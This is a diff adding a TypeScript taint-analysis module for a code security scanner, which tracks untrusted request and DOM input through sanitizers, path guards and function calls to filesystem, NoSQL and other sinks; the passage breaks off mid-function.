@@ -1,0 +1,1942 @@
+import type { IngestedFile, ScanMode, TaintStep } from '../../shared/types';
+import {
+  type AstNode,
+  getMemberName,
+  getStringValue,
+  nodeCol,
+  nodeLine,
+  nodeText,
+  walkAst,
+} from './astParser';
+import { buildCodeEvidence } from './evidenceHelper';
+import type { RawDetection } from './layer1ConfigSecrets';
+import {
+  buildProjectTaintGraph,
+  type IndexedFunction,
+  type ParsedModule,
+  type ProjectTaintGraph,
+  resolveStaticCallee,
+} from './taintGraph';
+import { getRulePerspectives } from './threatMappingRegistry';
+
+export type SanitizerContext = 'sql' | 'nosql' | 'cmd' | 'path' | 'html' | 'ssrf' | 'redirect' | 'code';
+
+interface PathTaintState {
+  isResolvedOrNormalized: boolean;
+  baseDirExpr?: string;
+  hasSeparatorBoundaryCheck: boolean;
+  hasWeakPrefixCheckOnly: boolean;
+  usedBasenameOnly: boolean;
+}
+
+interface TaintValue {
+  sourceLabel: string;
+  sourceFile: string;
+  sourceLine: number;
+  sourceSnippet: string;
+  sanitizedFor: Set<SanitizerContext>;
+  pathState: PathTaintState;
+  steps: TaintStep[];
+}
+
+interface EvalResult {
+  value: TaintValue | null;
+  props?: Map<string, TaintValue>;
+}
+
+interface TaintEnv {
+  vars: Map<string, TaintValue>;
+  props: Map<string, Map<string, TaintValue>>;
+  /** Maps `rel` variable created by `path.relative(base, targetVar)` -> `targetVar` */
+  relativePathOf: Map<string, string>;
+}
+
+interface AnalysisBudget {
+  callInvocations: number;
+  maxCalls: number;
+  maxDepth: number;
+}
+
+const MAX_CALL_DEPTH = 4;
+const MAX_CALL_INVOCATIONS_PER_SCAN = 400;
+
+const FS_SINKS = new Set([
+  'readFile',
+  'readFileSync',
+  'writeFile',
+  'writeFileSync',
+  'appendFile',
+  'appendFileSync',
+  'unlink',
+  'unlinkSync',
+  'rm',
+  'rmSync',
+  'createReadStream',
+  'createWriteStream',
+  'sendFile',
+  'open',
+  'readdir',
+  'readdirSync',
+]);
+
+const NOSQL_SINKS = new Set([
+  'find',
+  'findOne',
+  'findOneAndUpdate',
+  'findOneAndDelete',
+  'findOneAndReplace',
+  'updateOne',
+  'updateMany',
+  'deleteOne',
+  'deleteMany',
+  'replaceOne',
+  'countDocuments',
+  'aggregate',
+]);
+
+function cloneTaint(tv: TaintValue): TaintValue {
+  return {
+    sourceLabel: tv.sourceLabel,
+    sourceFile: tv.sourceFile,
+    sourceLine: tv.sourceLine,
+    sourceSnippet: tv.sourceSnippet,
+    sanitizedFor: new Set(tv.sanitizedFor),
+    pathState: { ...tv.pathState },
+    steps: [...tv.steps],
+  };
+}
+
+function appendStep(tv: TaintValue, step: TaintStep): TaintValue {
+  const next = cloneTaint(tv);
+  const last = next.steps[next.steps.length - 1];
+  if (!last || last.file !== step.file || last.line !== step.line || last.label !== step.label) {
+    next.steps.push(step);
+  }
+  return next;
+}
+
+function cloneEnv(env: TaintEnv): TaintEnv {
+  const vars = new Map<string, TaintValue>();
+  for (const [k, v] of env.vars.entries()) vars.set(k, cloneTaint(v));
+  const props = new Map<string, Map<string, TaintValue>>();
+  for (const [obj, pMap] of env.props.entries()) {
+    const copy = new Map<string, TaintValue>();
+    for (const [pk, pv] of pMap.entries()) copy.set(pk, cloneTaint(pv));
+    props.set(obj, copy);
+  }
+  return {
+    vars,
+    props,
+    relativePathOf: new Map(env.relativePathOf),
+  };
+}
+
+function createEmptyEnv(): TaintEnv {
+  return {
+    vars: new Map(),
+    props: new Map(),
+    relativePathOf: new Map(),
+  };
+}
+
+function makeSourceTaint(label: string, file: IngestedFile, line: number, snippet: string): TaintValue {
+  const trimmed = snippet.trim().slice(0, 140);
+  return {
+    sourceLabel: label,
+    sourceFile: file.path,
+    sourceLine: line,
+    sourceSnippet: trimmed,
+    sanitizedFor: new Set(),
+    pathState: {
+      isResolvedOrNormalized: false,
+      hasSeparatorBoundaryCheck: false,
+      hasWeakPrefixCheckOnly: false,
+      usedBasenameOnly: false,
+    },
+    steps: [
+      {
+        role: 'source',
+        label: `Untrusted input: ${label}`,
+        file: file.path,
+        line,
+        snippet: trimmed,
+      },
+    ],
+  };
+}
+
+function classifyFileLayer(file: IngestedFile): 'frontend' | 'backend' | 'shared' {
+  const lower = file.path.toLowerCase();
+  if (
+    lower.endsWith('.tsx') ||
+    lower.endsWith('.jsx') ||
+    lower.includes('/client/') ||
+    lower.includes('/frontend/') ||
+    lower.includes('/components/') ||
+    lower.includes('/pages/')
+  ) {
+    return 'frontend';
+  }
+  if (
+    lower.includes('/server/') ||
+    lower.includes('/backend/') ||
+    lower.includes('/routes/') ||
+    lower.includes('/controllers/') ||
+    lower.includes('/services/') ||
+    lower.includes('/api/') ||
+    /\b(?:express|child_process|fs|pg|mongoose|mongodb|mysql|sqlite|http|https)\b/.test(file.content)
+  ) {
+    return 'backend';
+  }
+  return 'shared';
+}
+
+function isConstantLiteralNode(node: AstNode | null | undefined): boolean {
+  if (!node) return false;
+  if (
+    node.type === 'StringLiteral' ||
+    node.type === 'NumericLiteral' ||
+    node.type === 'BooleanLiteral' ||
+    node.type === 'NullLiteral'
+  ) {
+    return true;
+  }
+  if (node.type === 'TemplateLiteral') {
+    const exprs = (node.expressions as AstNode[] | undefined) || [];
+    return exprs.length === 0 || exprs.every((e) => isConstantLiteralNode(e));
+  }
+  return false;
+}
+
+function detectDirectUntrustedSource(
+  code: string,
+  node: AstNode,
+  allowFrontend: boolean,
+  allowBackend: boolean,
+): string | null {
+  const text = nodeText(code, node).trim();
+
+  if (allowBackend) {
+    const reqMatch = text.match(
+      /^(?:req|request)\.(body|query|params|headers|cookies|originalUrl|url|file\.originalname)(?:\.[A-Za-z0-9_$]+|\[[^\]]+\])*/,
+    );
+    if (reqMatch) return reqMatch[0];
+  }
+
+  if (allowFrontend) {
+    const domMatch = text.match(
+      /^(?:window\.)?location\.(?:search|hash|href|pathname)\b|^document\.cookie\b|^(?:event|evt|e|msg)\.data(?:\.[A-Za-z0-9_$]+)*|^(?:e|evt|event)\.target\.value\b/,
+    );
+    if (domMatch) return domMatch[0];
+    if (/^new\s+URLSearchParams\s*\(\s*(?:window\.)?location\.(?:search|hash)\s*\)/.test(text)) {
+      return 'URLSearchParams(location)';
+    }
+    if (/\.value$/.test(text) && /(?:input|field|search|query|form|textarea|el)/i.test(text)) {
+      return text;
+    }
+  }
+
+  return null;
+}
+
+function stmtAlwaysExits(stmt: AstNode | null | undefined): boolean {
+  if (!stmt) return false;
+  if (stmt.type === 'ReturnStatement' || stmt.type === 'ThrowStatement') return true;
+  if (stmt.type === 'BlockStatement') {
+    const body = (stmt.body as AstNode[] | undefined) || [];
+    return body.some((s) => stmtAlwaysExits(s));
+  }
+  return false;
+}
+
+function isSeparatorBoundPrefixExpr(code: string, argNode: AstNode | undefined): boolean {
+  if (!argNode) return false;
+  const txt = nodeText(code, argNode);
+  // Valid separator-terminated boundary: `baseDir + path.sep`, `baseDir + '/'`, `${baseDir}/`, `${baseDir}${path.sep}`
+  if (/\+\s*(?:path\.sep|['"]\/['"]|['"]\\\\['"])/.test(txt)) return true;
+  if (/\$\{[^}]+\}\s*(?:\/|\\\\|\$\{path\.sep\})/.test(txt)) return true;
+  if (/\.endsWith\s*\(\s*(?:path\.sep|['"]\/['"])\s*\)/.test(txt)) return true;
+  return false;
+}
+
+interface GuardInfo {
+  kind: 'path-strong' | 'path-weak' | 'nosql-scalar' | 'sql-numeric' | 'ssrf-allowlist' | 'redirect-relative';
+  varName: string;
+  negated: boolean;
+}
+
+function extractGuardFromCondition(code: string, test: AstNode | undefined, env: TaintEnv): GuardInfo[] {
+  if (!test) return [];
+  const results: GuardInfo[] = [];
+
+  const inspectSingle = (node: AstNode, negated: boolean) => {
+    // Unwrap unary `!expr`
+    if (node.type === 'UnaryExpression' && node.operator === '!' && node.argument) {
+      inspectSingle(node.argument as AstNode, !negated);
+      return;
+    }
+
+    // Handle `&&` / `||`
+    if (node.type === 'LogicalExpression') {
+      inspectSingle(node.left as AstNode, negated);
+      inspectSingle(node.right as AstNode, negated);
+      return;
+    }
+
+    // 1. Path startsWith check: `resolvedPath.startsWith(baseDir + path.sep)` vs weak `resolvedPath.startsWith(baseDir)`
+    if (node.type === 'CallExpression') {
+      const callee = node.callee as AstNode | undefined;
+      const args = (node.arguments as AstNode[] | undefined) || [];
+      if (callee?.type === 'MemberExpression' && getMemberName(callee) === 'startsWith' && args.length >= 1) {
+        const objNode = callee.object as AstNode | undefined;
+        if (objNode?.type === 'Identifier' && typeof objNode.name === 'string') {
+          const varName = objNode.name;
+          const argStr = getStringValue(args[0]);
+
+          // Case A: `rel.startsWith('..')` where `rel = path.relative(base, targetVar)`
+          if (argStr === '..' && env.relativePathOf.has(varName)) {
+            const targetVar = env.relativePathOf.get(varName)!;
+            // `if (rel.startsWith('..')) return` -> negated=false means inside consequent it's UNSAFE, so early-return guards AFTER!
+            results.push({ kind: 'path-strong', varName: targetVar, negated: !negated });
+            return;
+          }
+
+          // Case B: `targetVar.startsWith('/')` for relative redirect
+          if (argStr === '/' && env.vars.has(varName)) {
+            results.push({ kind: 'redirect-relative', varName, negated });
+            return;
+          }
+
+          // Case C: `resolvedPath.startsWith(...)`
+          if (env.vars.has(varName)) {
+            if (isSeparatorBoundPrefixExpr(code, args[0])) {
+              results.push({ kind: 'path-strong', varName, negated });
+            } else {
+              results.push({ kind: 'path-weak', varName, negated });
+            }
+            return;
+          }
+        }
+      }
+
+      // 2. Allowlist check: `ALLOWED_HOSTS.includes(parsed.hostname)` or `ALLOWED.has(host)`
+      if (callee?.type === 'MemberExpression' && (getMemberName(callee) === 'includes' || getMemberName(callee) === 'has') && args.length >= 1) {
+        const objText = nodeText(code, callee.object as AstNode);
+        const argText = nodeText(code, args[0]);
+        if (/allow|whitelist|safe|trusted|host/i.test(objText)) {
+          for (const varName of env.vars.keys()) {
+            if (argText === varName || argText.startsWith(`${varName}.`) || /hostname|host|origin/.test(argText)) {
+              results.push({ kind: 'ssrf-allowlist', varName, negated });
+            }
+          }
+        }
+      }
+
+      // 3. Number.isFinite(x) / Number.isInteger(x)
+      const calleeText = nodeText(code, callee);
+      if ((calleeText === 'Number.isFinite' || calleeText === 'Number.isInteger') && args.length >= 1 && args[0].type === 'Identifier') {
+        results.push({ kind: 'sql-numeric', varName: String(args[0].name), negated });
+      }
+    }
+
+    // 4. `typeof x === 'string'` or `typeof x !== 'string'`
+    if (node.type === 'BinaryExpression' && (node.operator === '===' || node.operator === '==' || node.operator === '!==' || node.operator === '!=')) {
+      const left = node.left as AstNode | undefined;
+      const right = node.right as AstNode | undefined;
+      const isNotEqual = node.operator === '!==' || node.operator === '!=';
+
+      const checkTypeof = (typeofNode: AstNode | undefined, literalNode: AstNode | undefined) => {
+        if (typeofNode?.type === 'UnaryExpression' && typeofNode.operator === 'typeof') {
+          const arg = typeofNode.argument as AstNode | undefined;
+          const typeStr = getStringValue(literalNode);
+          if (arg?.type === 'Identifier' && typeof arg.name === 'string' && typeStr) {
+            const effNegated = isNotEqual ? !negated : negated;
+            if (typeStr === 'string' || typeStr === 'boolean') {
+              results.push({ kind: 'nosql-scalar', varName: arg.name, negated: effNegated });
+            } else if (typeStr === 'number') {
+              results.push({ kind: 'sql-numeric', varName: arg.name, negated: effNegated });
+            }
+          }
+        }
+      };
+
+      checkTypeof(left, right);
+      checkTypeof(right, left);
+    }
+  };
+
+  inspectSingle(test, false);
+  return results;
+}
+
+function applyGuardToEnv(env: TaintEnv, guard: GuardInfo): void {
+  const tv = env.vars.get(guard.varName);
+  if (!tv) return;
+  const updated = cloneTaint(tv);
+  if (guard.kind === 'path-strong') {
+    updated.pathState.hasSeparatorBoundaryCheck = true;
+    updated.sanitizedFor.add('path');
+  } else if (guard.kind === 'path-weak') {
+    updated.pathState.hasWeakPrefixCheckOnly = true;
+  } else if (guard.kind === 'nosql-scalar') {
+    updated.sanitizedFor.add('nosql');
+  } else if (guard.kind === 'sql-numeric') {
+    updated.sanitizedFor.add('nosql');
+    updated.sanitizedFor.add('sql');
+  } else if (guard.kind === 'ssrf-allowlist') {
+    updated.sanitizedFor.add('ssrf');
+  } else if (guard.kind === 'redirect-relative') {
+    updated.sanitizedFor.add('redirect');
+  }
+  env.vars.set(guard.varName, updated);
+}
+
+function getPropertyTaintOrWhole(
+  res: EvalResult,
+  sinkCtx: SanitizerContext,
+): { taint: TaintValue; propName?: string } | null {
+  if (res.value && !res.value.sanitizedFor.has(sinkCtx)) {
+    return { taint: res.value };
+  }
+  if (res.props) {
+    for (const [k, tv] of res.props.entries()) {
+      if (!tv.sanitizedFor.has(sinkCtx)) {
+        return { taint: tv, propName: k };
+      }
+    }
+  }
+  return null;
+}
+
+function isUnsanitizedFor(tv: TaintValue | null, ctx: SanitizerContext): tv is TaintValue {
+  return tv !== null && !tv.sanitizedFor.has(ctx);
+}
+
+export function runLayer3SourceToSink(
+  files: IngestedFile[],
+  mode: ScanMode,
+): { detections: RawDetection[]; filesAnalyzed: number } {
+  const detections: RawDetection[] = [];
+  const emittedKeys = new Set<string>();
+  const graph: ProjectTaintGraph = buildProjectTaintGraph(files);
+  let filesAnalyzed = 0;
+
+  const budget: AnalysisBudget = {
+    callInvocations: 0,
+    maxCalls: MAX_CALL_INVOCATIONS_PER_SCAN,
+    maxDepth: MAX_CALL_DEPTH,
+  };
+
+  const emitOnce = (det: RawDetection) => {
+    const key = `${det.file}::${det.vulnFamily}::${det.sinkKey || det.line}`;
+    if (emittedKeys.has(key)) return;
+    emittedKeys.add(key);
+    detections.push(det);
+  };
+
+  const makeFinalSteps = (
+    tv: TaintValue,
+    sinkLabel: string,
+    sinkFile: IngestedFile,
+    sinkLine: number,
+    sinkSnippet: string,
+  ): TaintStep[] => {
+    const steps: TaintStep[] = [...tv.steps];
+    steps.push({
+      role: 'sink',
+      label: sinkLabel,
+      file: sinkFile.path,
+      line: sinkLine,
+      snippet: sinkSnippet.trim().slice(0, 140),
+    });
+    return steps;
+  };
+
+  const analyzeModule = (mod: ParsedModule) => {
+    const file = mod.file;
+    const layer = classifyFileLayer(file);
+    const allowFrontend = (mode === 'frontend' || mode === 'fullstack') && layer !== 'backend';
+    const allowBackend = (mode === 'backend' || mode === 'fullstack') && layer !== 'frontend';
+    if (!allowFrontend && !allowBackend) return;
+    filesAnalyzed++;
+
+    const analyzeBody = (
+      currentMod: ParsedModule,
+      bodyNode: AstNode,
+      env: TaintEnv,
+      depth: number,
+      callStack: Set<string>,
+      isFrontendCtx: boolean,
+      isBackendCtx: boolean,
+    ): EvalResult => {
+      const curFile = currentMod.file;
+      const curCode = curFile.content;
+      let returnResult: EvalResult = { value: null };
+
+      const evaluateExpr = (expr: AstNode | null | undefined, curEnv: TaintEnv): EvalResult => {
+        if (!expr) return { value: null };
+
+        // 1. Constant literal is always clean
+        if (isConstantLiteralNode(expr)) {
+          return { value: null };
+        }
+
+        // 2. Direct untrusted source expression (req.body.x, window.location.search, event.data, etc.)
+        const directSource = detectDirectUntrustedSource(curCode, expr, isFrontendCtx, isBackendCtx);
+        if (directSource) {
+          return {
+            value: makeSourceTaint(directSource, curFile, nodeLine(expr), nodeText(curCode, expr)),
+          };
+        }
+
+        // 3. Unwrap TypeScript type assertions / await / parens
+        if (
+          expr.type === 'AwaitExpression' ||
+          expr.type === 'TSAsExpression' ||
+          expr.type === 'TSNonNullExpression' ||
+          expr.type === 'TSTypeAssertion' ||
+          expr.type === 'ParenthesizedExpression'
+        ) {
+          const inner = (expr.argument || expr.expression) as AstNode | undefined;
+          return evaluateExpr(inner, curEnv);
+        }
+
+        // 4. Identifier lookup (preserves both whole-var taint AND field-sensitive property map!)
+        if (expr.type === 'Identifier' && typeof expr.name === 'string') {
+          const v = curEnv.vars.get(expr.name) || null;
+          const p = curEnv.props.get(expr.name);
+          return {
+            value: v ? cloneTaint(v) : null,
+            props: p ? new Map(Array.from(p.entries()).map(([k, tv]) => [k, cloneTaint(tv)])) : undefined,
+          };
+        }
+
+        // 5. MemberExpression / OptionalMemberExpression lookup (`payload.userId` vs `payload.role`!)
+        if (expr.type === 'MemberExpression' || expr.type === 'OptionalMemberExpression') {
+          const obj = expr.object as AstNode | undefined;
+          const propName = getMemberName(expr);
+
+          // Field-sensitive lookup on tracked object variable
+          if (obj?.type === 'Identifier' && typeof obj.name === 'string') {
+            const objProps = curEnv.props.get(obj.name);
+            if (objProps && propName) {
+              if (objProps.has(propName)) {
+                return { value: cloneTaint(objProps.get(propName)!) };
+              }
+              // Known clean sibling property on an object literal!
+              if (!curEnv.vars.has(obj.name)) {
+                return { value: null };
+              }
+            }
+            const wholeObj = curEnv.vars.get(obj.name);
+            if (wholeObj) {
+              return { value: cloneTaint(wholeObj) };
+            }
+          }
+
+          // Nested member expression (`a.b.c`)
+          const objEval = evaluateExpr(obj, curEnv);
+          if (propName && objEval.props) {
+            if (objEval.props.has(propName)) {
+              return { value: cloneTaint(objEval.props.get(propName)!) };
+            }
+            if (!objEval.value) return { value: null };
+          }
+          if (objEval.value) return { value: objEval.value };
+          return { value: null };
+        }
+
+        // 6. ObjectExpression — field-sensitive tracking (`{ userId: req.body.id, role: 'viewer' }`)
+        if (expr.type === 'ObjectExpression') {
+          const propMap = new Map<string, TaintValue>();
+          let spreadTaint: TaintValue | null = null;
+          for (const p of (expr.properties as AstNode[] | undefined) || []) {
+            if (p.type === 'SpreadElement') {
+              const spEval = evaluateExpr(p.argument as AstNode, curEnv);
+              if (spEval.value) spreadTaint = spEval.value;
+              if (spEval.props) {
+                for (const [k, tv] of spEval.props.entries()) propMap.set(k, cloneTaint(tv));
+              }
+            } else if (p.type === 'ObjectProperty') {
+              const keyName = String((p.key as AstNode | undefined)?.name || getStringValue(p.key as AstNode) || '');
+              const valEval = evaluateExpr(p.value as AstNode, curEnv);
+              if (keyName) {
+                if (valEval.value) {
+                  propMap.set(
+                    keyName,
+                    appendStep(valEval.value, {
+                      role: 'propagator',
+                      label: `Assigned to object property ".${keyName}"`,
+                      file: curFile.path,
+                      line: nodeLine(p),
+                      snippet: nodeText(curCode, p).slice(0, 120),
+                    }),
+                  );
+                } else if (valEval.props && valEval.props.size > 0) {
+                  // Nested tainted object property
+                  const firstNested = valEval.props.values().next().value as TaintValue;
+                  propMap.set(keyName, cloneTaint(firstNested));
+                }
+              }
+            }
+          }
+          return {
+            value: spreadTaint,
+            props: propMap.size > 0 ? propMap : undefined,
+          };
+        }
+
+        // 7. ArrayExpression
+        if (expr.type === 'ArrayExpression') {
+          for (const el of (expr.elements as (AstNode | null)[] | undefined) || []) {
+            if (!el) continue;
+            const r = evaluateExpr(el, curEnv);
+            if (r.value) return { value: r.value };
+          }
+          return { value: null };
+        }
+
+        // 8. TemplateLiteral & BinaryExpression (`+`)
+        if (expr.type === 'TemplateLiteral') {
+          for (const sub of (expr.expressions as AstNode[] | undefined) || []) {
+            const r = evaluateExpr(sub, curEnv);
+            if (r.value) return { value: r.value };
+          }
+          return { value: null };
+        }
+        if (expr.type === 'BinaryExpression' && expr.operator === '+') {
+          const left = evaluateExpr(expr.left as AstNode, curEnv);
+          const right = evaluateExpr(expr.right as AstNode, curEnv);
+          if (left.value && right.value) {
+            // Merge sanitizers conservatively (intersection only)
+            const merged = cloneTaint(left.value);
+            for (const s of Array.from(merged.sanitizedFor)) {
+              if (!right.value.sanitizedFor.has(s)) merged.sanitizedFor.delete(s);
+            }
+            return { value: merged };
+          }
+          return left.value ? { value: left.value } : { value: right.value };
+        }
+
+        // 9. LogicalExpression (`a || 'default'`, `a ?? 'default'`) & ConditionalExpression
+        if (expr.type === 'LogicalExpression') {
+          const left = evaluateExpr(expr.left as AstNode, curEnv);
+          if (left.value) return left;
+          return evaluateExpr(expr.right as AstNode, curEnv);
+        }
+        if (expr.type === 'ConditionalExpression') {
+          const cons = evaluateExpr(expr.consequent as AstNode, curEnv);
+          if (cons.value) return cons;
+          return evaluateExpr(expr.alternate as AstNode, curEnv);
+        }
+
+        // 10. NewExpression (`new URLSearchParams(...)`, `new URL(...)`, `new ObjectId(...)`, `new Function(...)`)
+        if (expr.type === 'NewExpression') {
+          const calleeName = nodeText(curCode, expr.callee as AstNode);
+          const args = (expr.arguments as AstNode[] | undefined) || [];
+          if (calleeName === 'URLSearchParams' && args.length >= 1) {
+            const inner = evaluateExpr(args[0], curEnv);
+            if (inner.value) return inner;
+          }
+          if (calleeName === 'ObjectId' || calleeName.endsWith('.ObjectId')) {
+            if (args.length >= 1) {
+              const inner = evaluateExpr(args[0], curEnv);
+              if (inner.value) {
+                const s = cloneTaint(inner.value);
+                s.sanitizedFor.add('nosql');
+                return { value: s };
+              }
+            }
+          }
+          if (calleeName === 'Function') {
+            checkSinkCallOrNew(currentMod, expr, curEnv, isFrontendCtx, isBackendCtx);
+          }
+          return { value: null };
+        }
+
+        // 11. CallExpression / OptionalCallExpression — context-sensitive sanitizers, path builders, API sources, sinks, and bounded inter-procedural calls!
+        if (expr.type === 'CallExpression' || expr.type === 'OptionalCallExpression') {
+          const callee = expr.callee as AstNode | undefined;
+          const args = (expr.arguments as AstNode[] | undefined) || [];
+          const calleeText = nodeText(curCode, callee);
+          const isMember = callee?.type === 'MemberExpression' || callee?.type === 'OptionalMemberExpression';
+          const mName = isMember ? getMemberName(callee) : null;
+
+          // Evaluate sinks first (so `db.query(...)`, `User.find(...)`, etc. are checked even inside expressions)
+          checkSinkCallOrNew(currentMod, expr, curEnv, isFrontendCtx, isBackendCtx);
+
+          // Context-sensitive sanitizers
+          if (/^(?:DOMPurify\.sanitize|sanitizeHtml|escapeHtml|xss)$/.test(calleeText) && args.length >= 1) {
+            const inner = evaluateExpr(args[0], curEnv);
+            if (inner.value) {
+              const next = appendStep(inner.value, {
+                role: 'propagator',
+                label: `Sanitized for HTML context via ${calleeText}()`,
+                file: curFile.path,
+                line: nodeLine(expr),
+                snippet: nodeText(curCode, expr).slice(0, 120),
+              });
+              next.sanitizedFor.add('html');
+              return { value: next };
+            }
+            return { value: null };
+          }
+
+          if (/^(?:Number|parseInt|parseFloat|Boolean)$/.test(calleeText) && args.length >= 1) {
+            const inner = evaluateExpr(args[0], curEnv);
+            if (inner.value) {
+              const next = appendStep(inner.value, {
+                role: 'propagator',
+                label: `Coerced to numeric/boolean scalar via ${calleeText}()`,
+                file: curFile.path,
+                line: nodeLine(expr),
+                snippet: nodeText(curCode, expr).slice(0, 120),
+              });
+              next.sanitizedFor.add('nosql');
+              next.sanitizedFor.add('sql');
+              next.sanitizedFor.add('redirect');
+              return { value: next };
+            }
+            return { value: null };
+          }
+
+          if ((calleeText === 'String' && args.length >= 1) || mName === 'toString') {
+            const targetArg = mName === 'toString' && callee?.type === 'MemberExpression' ? (callee.object as AstNode) : args[0];
+            const inner = evaluateExpr(targetArg, curEnv);
+            if (inner.value) {
+              const next = appendStep(inner.value, {
+                role: 'propagator',
+                label: 'Coerced to primitive string (blocks NoSQL operator objects only)',
+                file: curFile.path,
+                line: nodeLine(expr),
+                snippet: nodeText(curCode, expr).slice(0, 120),
+              });
+              next.sanitizedFor.add('nosql');
+              return { value: next };
+            }
+            return { value: null };
+          }
+
+          if (/mongoSanitize|sanitizeFilter/.test(calleeText) && args.length >= 1) {
+            const inner = evaluateExpr(args[0], curEnv);
+            if (inner.value) {
+              const next = cloneTaint(inner.value);
+              next.sanitizedFor.add('nosql');
+              return { value: next };
+            }
+            if (inner.props) {
+              const nextProps = new Map<string, TaintValue>();
+              for (const [k, tv] of inner.props.entries()) {
+                const c = cloneTaint(tv);
+                c.sanitizedFor.add('nosql');
+                nextProps.set(k, c);
+              }
+              return { value: null, props: nextProps };
+            }
+            return { value: null };
+          }
+
+          // encodeURIComponent() does NOT sanitize HTML XSS, SQL, CMDi, or Path Traversal!
+          if (calleeText === 'encodeURIComponent' && args.length >= 1) {
+            const inner = evaluateExpr(args[0], curEnv);
+            if (inner.value) {
+              return {
+                value: appendStep(inner.value, {
+                  role: 'propagator',
+                  label: 'Passed through encodeURIComponent() (URL-component only; NOT safe for HTML/SQL/Path)',
+                  file: curFile.path,
+                  line: nodeLine(expr),
+                  snippet: nodeText(curCode, expr).slice(0, 120),
+                }),
+              };
+            }
+            return { value: null };
+          }
+
+          // path.basename(x) — strips separators, but does NOT alone prove directory confinement or symlink safety
+          if ((calleeText === 'path.basename' || calleeText === 'basename') && args.length >= 1) {
+            const inner = evaluateExpr(args[0], curEnv);
+            if (inner.value) {
+              const next = appendStep(inner.value, {
+                role: 'propagator',
+                label: 'Stripped path separators with path.basename() (still requires canonical resolve + boundary/symlink check)',
+                file: curFile.path,
+                line: nodeLine(expr),
+                snippet: nodeText(curCode, expr).slice(0, 120),
+              });
+              next.pathState.usedBasenameOnly = true;
+              return { value: next };
+            }
+            return { value: null };
+          }
+
+          // path.resolve(base, userPath) / path.join(base, userPath) / path.normalize(userPath)
+          if (
+            callee?.type === 'MemberExpression' &&
+            (mName === 'resolve' || mName === 'join' || mName === 'normalize') &&
+            /\bpath\b/.test(nodeText(curCode, callee.object as AstNode))
+          ) {
+            let found: TaintValue | null = null;
+            for (const a of args) {
+              const ev = evaluateExpr(a, curEnv);
+              if (ev.value) {
+                found = ev.value;
+                break;
+              }
+            }
+            if (found) {
+              const next = appendStep(found, {
+                role: 'propagator',
+                label: `Constructed filesystem path via path.${mName}()`,
+                file: curFile.path,
+                line: nodeLine(expr),
+                snippet: nodeText(curCode, expr).slice(0, 120),
+              });
+              if (mName === 'resolve' || mName === 'normalize') {
+                next.pathState.isResolvedOrNormalized = true;
+                if (args.length >= 2) {
+                  next.pathState.baseDirExpr = nodeText(curCode, args[0]);
+                }
+              }
+              return { value: next };
+            }
+            return { value: null };
+          }
+
+          // Frontend untrusted API response (`res.json()`, `response.text()`) & URLSearchParams.get() & FormData.get()
+          if (isFrontendCtx && callee?.type === 'MemberExpression') {
+            const objEval = evaluateExpr(callee.object as AstNode, curEnv);
+            if (mName === 'get' && objEval.value) {
+              return {
+                value: appendStep(objEval.value, {
+                  role: 'propagator',
+                  label: `Read parameter via .get(${args[0] ? nodeText(curCode, args[0]) : ''})`,
+                  file: curFile.path,
+                  line: nodeLine(expr),
+                  snippet: nodeText(curCode, expr).slice(0, 120),
+                }),
+              };
+            }
+            if ((mName === 'json' || mName === 'text') && /\b(?:res|response|resp)\b/i.test(nodeText(curCode, callee.object as AstNode))) {
+              return {
+                value: makeSourceTaint(
+                  `API response (${calleeText}())`,
+                  curFile,
+                  nodeLine(expr),
+                  nodeText(curCode, expr),
+                ),
+              };
+            }
+            // String transformations preserve taint (trim, toLowerCase, replace, slice, concat, substring)
+            if (
+              mName &&
+              ['trim', 'toLowerCase', 'toUpperCase', 'slice', 'substring', 'substr', 'concat', 'replace', 'split', 'join'].includes(mName) &&
+              objEval.value
+            ) {
+              return { value: objEval.value };
+            }
+          } else if (callee?.type === 'MemberExpression') {
+            // Backend string transformations preserve taint
+            const objEval = evaluateExpr(callee.object as AstNode, curEnv);
+            if (
+              mName &&
+              ['trim', 'toLowerCase', 'toUpperCase', 'slice', 'substring', 'substr', 'concat', 'replace', 'split', 'join'].includes(mName) &&
+              objEval.value
+            ) {
+              return { value: objEval.value };
+            }
+          }
+
+          // Bounded Inter-Procedural Static Call Resolution (same file OR local relative import)
+          if (depth < budget.maxDepth && budget.callInvocations < budget.maxCalls) {
+            const argEvals = args.map((a) => evaluateExpr(a, curEnv));
+            const anyArgTainted = argEvals.some(
+              (ae) => ae.value !== null || (ae.props && ae.props.size > 0),
+            );
+            const resolved = resolveStaticCallee(graph, currentMod, callee);
+            if (resolved && !callStack.has(resolved.fn.id)) {
+              // Trace into callee whenever an argument is tainted OR to resolve a helper returning tainted data
+              if (anyArgTainted || resolved.fn.file.path === curFile.path) {
+                budget.callInvocations++;
+                const calleeEnv = createEmptyEnv();
+                const fnParams = resolved.fn.params;
+
+                for (let i = 0; i < fnParams.length; i++) {
+                  const param = fnParams[i];
+                  const argEval = argEvals[i];
+                  if (!argEval) continue;
+                  const bindStep = (tv: TaintValue, pName: string) =>
+                    appendStep(tv, {
+                      role: 'propagator',
+                      label: `Passed to ${resolved.fn.name}(${pName}) in ${resolved.fn.file.path}`,
+                      file: curFile.path,
+                      line: nodeLine(expr),
+                      snippet: nodeText(curCode, expr).slice(0, 120),
+                    });
+
+                  if (param.type === 'Identifier' && typeof param.name === 'string') {
+                    if (argEval.value) {
+                      calleeEnv.vars.set(param.name, bindStep(argEval.value, param.name));
+                    }
+                    if (argEval.props && argEval.props.size > 0) {
+                      const mapped = new Map<string, TaintValue>();
+                      for (const [k, tv] of argEval.props.entries()) {
+                        mapped.set(k, bindStep(tv, `${param.name}.${k}`));
+                      }
+                      calleeEnv.props.set(param.name, mapped);
+                    }
+                  } else if (param.type === 'ObjectPattern') {
+                    for (const p of (param.properties as AstNode[] | undefined) || []) {
+                      if (p.type !== 'ObjectProperty') continue;
+                      const keyName = String((p.key as AstNode | undefined)?.name || '');
+                      const localName = String((p.value as AstNode | undefined)?.name || keyName);
+                      if (!keyName || !localName) continue;
+                      if (argEval.props?.has(keyName)) {
+                        calleeEnv.vars.set(localName, bindStep(argEval.props.get(keyName)!, localName));
+                      } else if (argEval.value) {
+                        calleeEnv.vars.set(localName, bindStep(argEval.value, localName));
+                      }
+                    }
+                  } else if (param.type === 'AssignmentPattern') {
+                    const leftParam = param.left as AstNode | undefined;
+                    if (leftParam?.type === 'Identifier' && typeof leftParam.name === 'string') {
+                      if (argEval.value) calleeEnv.vars.set(leftParam.name, bindStep(argEval.value, leftParam.name));
+                      if (argEval.props) calleeEnv.props.set(leftParam.name, argEval.props);
+                    }
+                  }
+                }
+
+                const nextStack = new Set(callStack);
+                nextStack.add(resolved.fn.id);
+                const ret = analyzeBody(
+                  resolved.targetMod,
